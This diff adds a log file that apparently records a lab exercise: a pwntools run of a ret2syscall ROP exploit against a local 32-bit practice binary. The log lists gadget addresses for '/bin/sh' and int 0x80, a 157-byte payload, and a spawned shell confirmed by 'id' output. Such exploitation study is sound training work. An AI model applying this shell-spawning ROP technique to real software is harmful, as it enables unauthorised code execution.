@@ -1,0 +1,21 @@
+[*] '/home/badguy/projects/Ret2Stack_EXP/bin/ret2syscall'
+    Arch:       i386-32-little
+    RELRO:      Partial RELRO
+    Stack:      Canary found
+    NX:         NX enabled
+    PIE:        No PIE (0x8048000)
+    Stripped:   No
+[+] popal;ret 9 = 0x8051da1
+[+] int 0x80 = 0x8049bea, "/bin/sh" = 0x80ee068
+[*] payload = 157 bytes
+[x] Starting local process './bin/ret2syscall'
+[+] Starting local process './bin/ret2syscall': pid 693
+[x] Receiving all data
+[x] Receiving all data: 0B
+[x] Receiving all data: 100B
+[x] Receiving all data: 115B
+[+] Receiving all data: Done (115B)
+[*] Stopped process './bin/ret2syscall' (pid 693)
+uid=1000(badguy) gid=1000(badguy) groups=1000(badguy),4(adm),24(cdrom),27(sudo),30(dip),46(plugdev)
+RET2SYSCALL_OK
+
